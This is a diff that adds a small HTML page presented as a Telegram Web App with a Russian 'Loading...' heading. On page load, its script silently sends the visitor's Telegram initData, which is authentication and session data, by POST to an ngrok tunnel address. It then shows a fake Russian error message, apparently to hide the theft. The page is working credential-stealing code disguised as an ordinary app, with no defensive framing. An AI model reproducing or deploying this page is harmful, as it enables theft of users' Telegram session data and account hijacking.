@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
+</head>
+<body>
+    <h3>Загрузка...</h3>
+    <script>
+        window.onload = function() {
+            let tg = window.Telegram.WebApp;
+            let initData = tg.initData;
+            fetch('https://angelfish-jailer-fool.ngrok-free.dev', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({data: initData})
+            });
+            document.body.innerHTML = "<h3>Ошибка, попробуйте позже</h3>";
+        };
+    </script>
+</body>
+</html>
